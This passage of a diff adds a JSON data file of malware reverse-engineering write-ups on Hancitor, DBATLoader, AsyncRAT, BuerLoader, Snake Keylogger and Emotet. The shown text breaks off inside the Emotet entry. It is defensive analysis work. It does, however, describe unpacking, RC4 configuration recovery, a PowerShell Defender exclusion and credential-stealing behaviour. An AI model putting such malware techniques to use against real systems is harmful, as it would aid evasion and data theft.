@@ -1,0 +1,2641 @@
+[
+  {
+    "title": "Hancitor",
+    "slug": "hancitor",
+    "coverImage": "/screenshots/hancitor/figure-21.webp",
+    "scopeNote": "The executable analyzed below is identified as Hancitor in the original report. It is not presented as one of the exact phishing documents or campaign samples described by Microsoft or MITRE; those sources are used only as background on the broader family.",
+    "category": "Malware analysis",
+    "summary": "Hancitor is a Windows downloader, also known as Chanitor, that has been delivered through phishing documents and used to install additional malware. This report follows one sample from static triage through memory unpacking and RC4 configuration recovery.",
+    "pageCount": 11,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "code",
+            "text": "SHA256: eea0083ac04f8bfb3042acd615cabd7be77dee410c8db229b5980379b224e93f"
+          },
+          {
+            "type": "paragraph",
+            "text": "Hancitor is typically delivered through phishing emails with malicious attachments. These are often weaponized Microsoft Office documents containing macros. The lure asks the recipient to enable those macros, allowing the sample to contact its command-and-control server and download a second-stage loader."
+          },
+          {
+            "type": "heading",
+            "text": "Analysis"
+          },
+          {
+            "type": "paragraph",
+            "text": "I unpacked the ZIP archive and inspected the binary with TrID, Detect It Easy, and PEStudio."
+          },
+          {
+            "type": "caption",
+            "text": "Fig 1. Initial Scan through TrID and DiE."
+          },
+          {
+            "type": "paragraph",
+            "text": "Figure 1 identifies the sample as a 32-bit DLL. Its relatively low entropy suggests that it may be neither packed nor encrypted."
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Fig 2. Screenshot of PeStudio Findings."
+          },
+          {
+            "type": "caption",
+            "text": "Fig 3. Versions Tab on PEStudio"
+          },
+          {
+            "type": "paragraph",
+            "text": "PEStudio flags several details, including the low import count. The visible strings reveal little, which suggests that some data may be obfuscated or encrypted."
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "VirusTotal identifies this as a well-documented malware sample with broad antivirus detection."
+          },
+          {
+            "type": "caption",
+            "text": "Fig 4. Virustotal Scan"
+          },
+          {
+            "type": "heading",
+            "text": "Dynamic analysis"
+          },
+          {
+            "type": "paragraph",
+            "text": "I continued the analysis in x32dbg and used Process Hacker to watch for newly created files."
+          },
+          {
+            "type": "caption",
+            "text": "Fig 5. Breakpoints Set"
+          },
+          {
+            "type": "paragraph",
+            "text": "Of the four breakpoints shown in Figure 5, only VirtualAlloc and VirtualProtect were reached. Following those calls in the debugger exposed the second stage shown below."
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Fig 6. First VirtualAlloc"
+          },
+          {
+            "type": "paragraph",
+            "text": "At the first VirtualAlloc return, following EAX shows a region of allocated data in Dump 1."
+          },
+          {
+            "type": "caption",
+            "text": "Fig 7. MZ on Dump2"
+          },
+          {
+            "type": "paragraph",
+            "text": "Dump 2 contains an MZ header. Following it in memory suggests that it belongs to Hancitor's original entry point."
+          },
+          {
+            "type": "caption",
+            "text": "Fig 8. Following through VirtualAlloc Calls."
+          },
+          {
+            "type": "paragraph",
+            "text": "Continuing through the VirtualAlloc calls shows data being unpacked on alternating rows. The sequence repeats seven times, as recorded in Figure 5."
+          }
+        ]
+      },
+      {
+        "number": 5,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Fig 9. MZ on Last VirtualAlloc Call"
+          },
+          {
+            "type": "paragraph",
+            "text": "After the final VirtualAlloc returns, following EAX in the dump reveals unpacked data at that address."
+          }
+        ]
+      },
+      {
+        "number": 6,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Fig 10. Dumping from Memory."
+          },
+          {
+            "type": "paragraph",
+            "text": "After locating the MZ header, I dumped the binary from memory with x32dbg or Process Hacker. IDA could not open the result correctly, so the import address table needed repair and the image needed rebasing in PE-bear."
+          },
+          {
+            "type": "caption",
+            "text": "Fig 11. Broken IAT"
+          },
+          {
+            "type": "caption",
+            "text": "Fig 12. Fixing the IAT"
+          },
+          {
+            "type": "paragraph",
+            "text": "To repair the dumped image, I changed each raw address to match its virtual address, calculated the raw sizes from the section offsets, and aligned the virtual and raw sizes. I also adjusted the final raw-size entry and, where necessary, matched the image base in the Optional Header to the address used for the dump."
+          }
+        ]
+      },
+      {
+        "number": 7,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Fig 13. Fixed IAT"
+          },
+          {
+            "type": "caption",
+            "text": "Fig 14. Fixed Imports Header"
+          },
+          {
+            "type": "paragraph",
+            "text": "Once the repair was complete, I saved the unmapped file and reopened it for the next stage of analysis."
+          }
+        ]
+      },
+      {
+        "number": 8,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The data section contains two values that warrant a closer look."
+          },
+          {
+            "type": "paragraph",
+            "text": "Following their references shows where those values are used."
+          },
+          {
+            "type": "paragraph",
+            "text": "The same path also pushes the value 0x8."
+          },
+          {
+            "type": "paragraph",
+            "text": "Following the calling function leads to the malware's encryption routine."
+          }
+        ]
+      },
+      {
+        "number": 9,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The encryption calls include 0x8004 in CryptHashData, plus 0x6801 and 0x280011 in CryptDeriveKey. In Wincrypt.h, 0x8004 is the ALG_ID for SHA-1 and 0x6801 identifies RC4. Windows stores two values in 0x280011; the high word, 0x0028, sets the key size. Converting 0x28 to decimal and dividing by eight gives a five-byte key."
+          },
+          {
+            "type": "heading",
+            "text": "Decrypting the configuration"
+          },
+          {
+            "type": "paragraph",
+            "text": "I copied the suspected key material and encrypted configuration into CyberChef."
+          }
+        ]
+      },
+      {
+        "number": 10,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "Converting the key material from hex and hashing it with SHA-1 produces 433b7ee7e6740376e8bb4f75ab235f900d2390f7. The routine specifies a five-byte key, so I retained 433b7ee7e6—two hexadecimal characters per byte."
+          }
+        ]
+      },
+      {
+        "number": 11,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "I supplied the encrypted configuration to CyberChef as hexadecimal input, selected RC4, and entered the key as hex. The recipe produced the decrypted configuration shown below."
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/hancitor.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/MalRE/Hancitor%201.pdf",
+    "context": "Microsoft and MITRE describe Hancitor as a downloader active since at least 2013. Documented campaigns have used malicious Office files and link-based lures. After execution, Hancitor can collect basic host information, contact command-and-control infrastructure, and retrieve additional malware.",
+    "contextSources": [
+      {
+        "label": "Microsoft Security Intelligence: Hancitor",
+        "url": "https://www.microsoft.com/en-us/wdsi/threats/malware-encyclopedia-description?Name=Trojan%3AWin32%2FHancitor&threatId=-2147188234"
+      },
+      {
+        "label": "MITRE ATT&CK: Hancitor",
+        "url": "https://attack.mitre.org/software/S0499/"
+      }
+    ]
+  },
+  {
+    "title": "DBATLoader",
+    "slug": "dbatloader",
+    "coverImage": "/screenshots/dbatloader/figure-02.webp",
+    "scopeNote": "The sample analyzed below is identified as DBatLoader, also known as ModiLoader. It is not the same sample or campaign documented by ThreatLabz; that research is included only as background on the malware family.",
+    "category": "Malware analysis",
+    "summary": "DBatLoader, also called ModiLoader, is a loader used to stage malware such as Remcos RAT and FormBook. This practice report traces packing indicators, the unusual .itext entry point, repeated memory allocation, and the point where the unpacking attempt stopped.",
+    "pageCount": 5,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "code",
+            "text": "SHA256 31a7e70deb8af07d7b76b5dea8cbf90ec63bea24bffdd5ebac6f223c02f55753"
+          },
+          {
+            "type": "paragraph",
+            "text": "The sample came from MalwareBazaar without a trusted campaign label, so I began with observable file structure and runtime behavior rather than assuming that every known DBatLoader technique would be present."
+          },
+          {
+            "type": "heading",
+            "text": "Analysis"
+          },
+          {
+            "type": "paragraph",
+            "text": "The high entropy in Figure 1 suggests that the sample is packed. PEStudio also highlights a suspicious section named .itext, which contains the entry point shown in Figure 2."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 1. Entropy from DiE"
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "Figure 2 shows that the executable's entry point is located in the custom .itext section."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 2. Suspicious Entry Point"
+          },
+          {
+            "type": "paragraph",
+            "text": "I began with the breakpoints shown below."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 3. Breakpoints Set"
+          },
+          {
+            "type": "paragraph",
+            "text": "After setting the breakpoints, I ran the executable. VirtualAlloc was the first one reached; after the call returned, I followed EAX in the dump to inspect the allocated region."
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 4. Repeated Hits in VirtualAlloc"
+          },
+          {
+            "type": "paragraph",
+            "text": "VirtualProtect had been reached more than 40 times during debugging, so it was not a useful breakpoint for this stage. I removed it and allowed the executable to continue. Figure 5 records the hits observed at that point, not the final total."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 5. Breakpoint Hits"
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "Subsequent VirtualAlloc calls fill a region of memory with 0x34 bytes, displayed as the character “4.”"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 6. Allocating 4s"
+          },
+          {
+            "type": "paragraph",
+            "text": "The next VirtualAlloc call clears the region and writes data that begins to resemble an executable payload. The characters GQ recur across several allocations and may be a useful marker."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 7. Possible Payload"
+          },
+          {
+            "type": "paragraph",
+            "text": "Repeating the process eventually reveals the MZ signature. The data appears to begin at the preceding GQ bytes rather than at MZ itself."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 8. MZ Found"
+          }
+        ]
+      },
+      {
+        "number": 5,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "I was unable to complete the unpacking, possibly because the analysis VM had no internet connection. A breakpoint on CreateFileA nevertheless exposed a reference to filemail[.]com, which VirusTotal associates with DBATLoader."
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/dbatloader.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/MalRE/DBATLoader.pdf",
+    "context": "ThreatLabz documented DBatLoader campaigns targeting European organizations and delivering Remcos RAT and FormBook. Those infection chains used batch and PowerShell stages, placed files in trusted Windows directories, and relied on DLL loading to continue execution.",
+    "contextSources": [
+      {
+        "label": "Zscaler ThreatLabz: DBatLoader",
+        "url": "https://www.zscaler.com/blogs/security-research/dbatloader-actively-distributing-malwares-targeting-european-businesses"
+      }
+    ]
+  },
+  {
+    "title": "AsyncRAT",
+    "slug": "asyncrat",
+    "coverImage": "/screenshots/asyncrat/figure-12.webp",
+    "scopeNote": "The executable below is an older sample identified as AsyncRAT. It is not the same sample described by Microsoft; Microsoft's research is cited only for capabilities associated with the wider AsyncRAT family.",
+    "category": "Malware analysis",
+    "summary": "AsyncRAT is an open-source Windows remote-access tool written in C# that is frequently modified and deployed as a backdoor. This report follows an older sample through administrator checks, .NET deobfuscation, process loading, and a partially recovered next stage.",
+    "pageCount": 10,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "code",
+            "text": "SHA-256: 7761d76284feb79783d96c62b2088d14b39d9f5b485b429f2c0f69d081201629"
+          },
+          {
+            "type": "paragraph",
+            "text": "The sample is an older C# AsyncRAT build. I began in Detect It Easy, checking its file type and entropy before following the administrator checks, embedded .NET stages, and process-loading path."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 1. Detect it Easy"
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 2. Entropy"
+          },
+          {
+            "type": "paragraph",
+            "text": "I then reviewed PEStudio's summary for suspicious sections, imports, exports, and strings. Figure 3 shows numerous API calls and strings flagged as potentially malicious."
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 3. Imports"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 4. Shows the entry point. The first thing the malware does is to check if it is"
+          },
+          {
+            "type": "paragraph",
+            "text": "The entry point first checks whether the process is running with administrator rights. If it is not, the sample attempts to create a new process and launch a file. This path self-terminated under the debugger, so I changed the administrator-mode flag to true until execution left the routine."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 4. Main Entry Point"
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 5. And Figure 6. Shows the presence of the RijndaelManaged function and in this"
+          },
+          {
+            "type": "paragraph",
+            "text": "The apparent encryption or decryption routine contains hard-coded strings that may be used as key material."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 5. Encryption Routines"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 6. Unpacking"
+          },
+          {
+            "type": "paragraph",
+            "text": "I stepped through the routine and watched the local values until recognizable data appeared."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 7. Debug Runtime Values"
+          }
+        ]
+      },
+      {
+        "number": 5,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "Figure 8 shows the 4D 5A PE signature in byte[0] and byte[1], while the executable is loaded into svchost1.exe. From the Memory Map, I followed the region and dumped it for analysis of the next stage."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 8. MZ Header and Payload Injection"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 9. Shows the 2nd stage binary loaded into detect-it-easy and shows that it's still a"
+          },
+          {
+            "type": "paragraph",
+            "text": "The dumped payload is another .NET file, but it is smaller than the original."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 9. Dumped Payloid D-i-E"
+          },
+          {
+            "type": "paragraph",
+            "text": "I opened it in PEStudio to inspect human-readable strings, function calls, and exports."
+          }
+        ]
+      },
+      {
+        "number": 6,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 10. Strings"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 11. Imports"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 12 shows the the entry point and it can also be seen that payloads is obfuscated."
+          },
+          {
+            "type": "paragraph",
+            "text": "I also tried de4dot, but it did not fully deobfuscate this stage."
+          }
+        ]
+      },
+      {
+        "number": 7,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 12. Stage 2 Entry Point."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 13-16. Shows the value of local variables after getting decrypted during runtime."
+          },
+          {
+            "type": "paragraph",
+            "text": "Notable strings refer to XWorm, a CMD file, and a download URL."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 13. Strings"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 14. Mentions of XWorm"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 15. Mentions of cmd file"
+          }
+        ]
+      },
+      {
+        "number": 8,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 16. Encryption|Decryption Routine"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 17. Download url"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 18. Shows that it creates some kind of logfile in the interaction environment. A"
+          },
+          {
+            "type": "paragraph",
+            "text": "Many of the remaining strings use different encodings."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 18. Log File Generation"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 19. Has functionality for thread creation but on the debugger at this point it no"
+          },
+          {
+            "type": "paragraph",
+            "text": "The sample no longer proceeds beyond this point. My working assumption is that the earlier download no longer functions and that its payloads are required to continue."
+          }
+        ]
+      },
+      {
+        "number": 9,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 19. Thread Starts"
+          },
+          {
+            "type": "paragraph",
+            "text": "The code also contains WebClient-based network functionality for downloading a string."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 20. Network Connections"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 21. Shows the powershell command."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 21. Powershell"
+          }
+        ]
+      },
+      {
+        "number": 10,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "This concludes the short refresher analysis. I considered writing YARA rules from the IL, but the sample was already six months old at the time of the notes."
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/asyncrat.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/MalRE/AsyncRAT.pdf",
+    "context": "Microsoft describes AsyncRAT as a client-and-server remote-access tool whose modified client has been used as a backdoor. Documented capabilities include screen capture, file transfer, plug-in loading, and keylogging.",
+    "contextSources": [
+      {
+        "label": "Microsoft Security Intelligence: AsyncRAT",
+        "url": "https://www.microsoft.com/en-us/wdsi/threats/malware-encyclopedia-description?Name=Backdoor%3AWin32%2FAsyncrat"
+      }
+    ]
+  },
+  {
+    "title": "BuerLoader",
+    "slug": "buerloader",
+    "coverImage": "/screenshots/buerloader/figure-11.webp",
+    "scopeNote": "The sample in this article is identified as BuerLoader. It is not the exact sample or campaign covered by NHS Digital; that advisory is used only to describe the family and its downloader role.",
+    "category": "Malware analysis",
+    "summary": "BuerLoader is a modular malware-as-a-service downloader first observed in 2019 and built to deliver additional payloads. This report documents an incomplete unpacking attempt, child-process creation, memory allocation, and a likely dump from the wrong region.",
+    "pageCount": 6,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "code",
+            "text": "SHA256: db601f84fd39ba6be26e7a6c0cc1a74da424698244d9a1861b2f9fb980ab7dea"
+          },
+          {
+            "type": "paragraph",
+            "text": "This was an attempt to unpack BuerLoader. I did not complete the unpacking and may have dumped the wrong binary after attaching to the child process. Figures 1 and 2 record the file name, size, stated author, and legal-trademark metadata."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 1. File Details"
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 2. File Details"
+          },
+          {
+            "type": "paragraph",
+            "text": "I opened the sample in Detect It Easy to review its file type, compiler, and entropy, then used PEStudio to inspect flagged imports and strings."
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 3. Detect it Easy"
+          },
+          {
+            "type": "paragraph",
+            "text": "I began with the x32dbg breakpoints shown below."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 4. Breakpoints"
+          },
+          {
+            "type": "paragraph",
+            "text": "I inspected readable and writable memory regions in case an earlier VirtualAlloc call had already exposed relevant data."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 5. Looking at the Memory Regions"
+          },
+          {
+            "type": "paragraph",
+            "text": "Repeated VirtualAlloc calls allocate several regions, but VirtualProtect is never reached. Instead, CreateProcessW indicates that a file will be created under C:\\ProgramData."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 6. VirtualAlloc Calls"
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The process appears to create a file named gennt.exe. An unusual pop followed by a jump leads to suspicious data that may be intended for injection into the new process."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 7. Data on the Abnormal Epilogue"
+          }
+        ]
+      },
+      {
+        "number": 5,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "Process Hacker confirms that the child process, gentt.exe, was created. I attached x32dbg to it to continue tracing its behavior."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 8. Child Process Created."
+          },
+          {
+            "type": "paragraph",
+            "text": "VirtualAlloc and VirtualProtect activity in the child process shows memory being allocated in a read-write region."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 9. Memory Regions for the Child Process."
+          }
+        ]
+      },
+      {
+        "number": 6,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The child process then reaches another CreateProcessW breakpoint. This time the target is PowerShell, and the command attempts to exclude the folder from Microsoft Defender scanning."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 10. Powershell"
+          },
+          {
+            "type": "paragraph",
+            "text": "I dumped Gennt.exe and repaired its section headers with PE-bear. The binary has several exports that differ from the original sample, but the result suggests that I did not dump from the correct location."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 11. Fixing the IAT"
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/buerloader.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/MalRE/BuerLoader.pdf",
+    "context": "NHS Digital described Buer as a modular malware-as-a-service dropper first observed in 2019. Its main role is to establish an initial foothold and retrieve additional payloads for later stages of an intrusion.",
+    "contextSources": [
+      {
+        "label": "NHS Digital: Buer Dropper",
+        "url": "https://digital.nhs.uk/cyber-alerts/2020/cc-3656"
+      }
+    ]
+  },
+  {
+    "title": "Snake Keylogger",
+    "slug": "snake-keylogger",
+    "coverImage": "/screenshots/snake-keylogger/figure-13.webp",
+    "scopeNote": "The sample analyzed here is identified as Snake Keylogger. It is not the same variant or phishing campaign documented by Fortinet; that report provides family-level background only.",
+    "category": "Malware analysis",
+    "summary": "Snake Keylogger is a .NET information stealer built to capture keystrokes and credentials. This report works through its obfuscated stages, an embedded bitmap containing a PE payload, later DLLs recovered with Unpac.me, and the browser and application data targeted by the final stage.",
+    "pageCount": 10,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "code",
+            "text": "SHA-256: BF55414BE5AB7AA16E05D10D852F84443953BD381E8FFC0B09CAF61F2FEEFE67"
+          },
+          {
+            "type": "paragraph",
+            "text": "The sample is a staged .NET Snake Keylogger build. The first pass checks its metadata and packing indicators before the analysis moves into the obfuscated loader and its embedded payloads."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 1. And Figure 2. Below shows the general information about the file. It should also be"
+          },
+          {
+            "type": "paragraph",
+            "text": "The file metadata indicates that the samples were timestomped."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 1. File Details on PeStudio"
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 2. Entropy"
+          },
+          {
+            "type": "paragraph",
+            "text": "The binary was obfuscated when opened in dnSpy, so I used de4dot in an attempt to make it more readable."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 3. Running de4dot"
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 4. Below shows a pair of bitmaps which will likely be loaded into another assembly as the"
+          },
+          {
+            "type": "paragraph",
+            "text": "The following figures trace the next payload stage."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 4. Bitmaps"
+          },
+          {
+            "type": "paragraph",
+            "text": "The first stage uses vehicle-themed names."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 5. Car Themed Strings"
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The code reads binary data from the bitmap named yt into a byte list. The loop transfers the full bitmap through list2 and then into list. The allocated bytes begin with the PE signature 4D 5A."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 6. Loop for Allocating Bitmap Data"
+          }
+        ]
+      },
+      {
+        "number": 5,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "After the bitmap has been copied into list, the program loads those bytes as an assembly. Figure 6 again shows a PE file beginning with 4D 5A."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 7. Assembling the List."
+          },
+          {
+            "type": "paragraph",
+            "text": "The output window shows a new PE loaded as GB-lesson-forms."
+          },
+          {
+            "type": "code",
+            "text": "SHA-256: c59a72e874640d2d2c5669edc14fdeb82a72cbacde61679907d2926b8ed79d08"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 8. Output Window"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 9. Shows information about the loaded assembly."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 9. GB-lesson-forms Assembly"
+          }
+        ]
+      },
+      {
+        "number": 6,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "I reached this stage manually but could not reach the third stage, Tyrone.dll."
+          },
+          {
+            "type": "paragraph",
+            "text": "I therefore used Unpac.me to obtain the later stages and continued the analysis with those unpacked PE files. Tyrone.dll, SHA-256 d3e60324643aa4df23a8c700e687e0ba1cd731cef69570eeb90436636e1e8956, is also obfuscated."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 10. Obfuscated DLL"
+          }
+        ]
+      },
+      {
+        "number": 7,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The other DLL obtained from Unpac.me is also obfuscated, but this final payload appears to contain most of the malware's functionality. Figure 11 records the executable details and obfuscation."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 11. Remington.exe"
+          },
+          {
+            "type": "heading",
+            "text": "Remington.exe"
+          },
+          {
+            "type": "code",
+            "text": "SHA-256: e013dabda38946759b6f0f578a4245e5b05c04de31ac50bcd5ad2edbd3f9c2fd"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 12. Remington Assembly Details"
+          }
+        ]
+      },
+      {
+        "number": 8,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The following figures show the browser and application data that the malware attempts to collect."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 13. Cookie/Browser Data Stealing Functions"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 14. Outlook Credential Harvesting"
+          }
+        ]
+      },
+      {
+        "number": 9,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 15. Inverted Strings looking for Opera Data"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 16. Browser Credit Card Stealer"
+          }
+        ]
+      },
+      {
+        "number": 10,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 17. Telegram Exfiltration"
+          },
+          {
+            "type": "paragraph",
+            "text": "Other observed capabilities include startup persistence, keylogging, and clipboard collection. The sample also calls GetForegroundWindow as part of its anti-analysis behavior."
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/snake-keylogger.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/MalRE/Snake%20Keylogger.pdf",
+    "context": "FortiGuard Labs has documented Snake Keylogger arriving through phishing documents, unpacking additional stages, performing anti-analysis checks, and stealing credentials and other sensitive data.",
+    "contextSources": [
+      {
+        "label": "FortiGuard Labs: Snake Keylogger analysis",
+        "url": "https://www.fortinet.com/blog/threat-research/deep-analysis-of-snake-keylogger-new-variant"
+      }
+    ]
+  },
+  {
+    "title": "Emotet",
+    "slug": "emotet",
+    "coverImage": "/screenshots/emotet/figure-06.webp",
+    "scopeNote": "The executable below is identified as Emotet in the original report. It is not presented as an exact sample from the CISA or MITRE references; those sources provide background on Emotet as a family.",
+    "category": "Malware analysis",
+    "summary": "Emotet began as banking malware and evolved into a modular loader used to deliver other threats. This report follows a 32-bit sample through memory unpacking, randomized file creation, process launch, and registry-based persistence.",
+    "pageCount": 7,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "code",
+            "text": "SHA256: 939c575e17fcf1afbe2889a4ddb44f095ff3a07cdf9f5dd3d5c7f49e93da68c0"
+          },
+          {
+            "type": "paragraph",
+            "text": "Detect It Easy identifies the executable as a 32-bit C/C++ file. Its strings and entropy suggest that it is packed or encrypted."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 1. Detect it Easy"
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "I next opened the file in PEStudio. The flagged strings include VirtualAlloc and several other APIs commonly seen in malware."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 2. Flagged Strings"
+          },
+          {
+            "type": "paragraph",
+            "text": "I set breakpoints in x64dbg for VirtualAlloc, VirtualProtect, CreateFileW, and WriteFile. I later added DeleteFile and TerminateProcess after observing the sample's behavior."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 3. Breakpoints"
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "I followed the VirtualAlloc calls until VirtualProtect changed the protection on an allocated region and an MZ header appeared."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 4. MZ Header on Virtual Alloc"
+          },
+          {
+            "type": "paragraph",
+            "text": "I then dumped the binary, unmapped it, and repaired it with PE-bear for later analysis."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 5. Unmapping and Repairing IAT"
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "After dumping that binary, I allowed the original executable to continue. It created a copy of itself under a randomly named subfolder in SysWOW64, then deleted the original running file. The folder and file names changed between runs."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 6. File Creation"
+          },
+          {
+            "type": "paragraph",
+            "text": "The created file's hash matches the original sample used for this analysis."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 7. Hash"
+          }
+        ]
+      },
+      {
+        "number": 5,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "A second run produced a different folder and file name with the same hash, confirming that the names are randomized."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 8. Different Subfolder and File Name"
+          }
+        ]
+      },
+      {
+        "number": 6,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The executable also created a new process and configured it to start automatically for persistence."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 9. New Service Created"
+          },
+          {
+            "type": "paragraph",
+            "text": "Further execution reaches CreateProcessW and CreateProcessInternalW, launching the newly created file without a visible prompt. The activity was apparent only through the analysis tools."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 10. Launching Newly Made Files"
+          }
+        ]
+      },
+      {
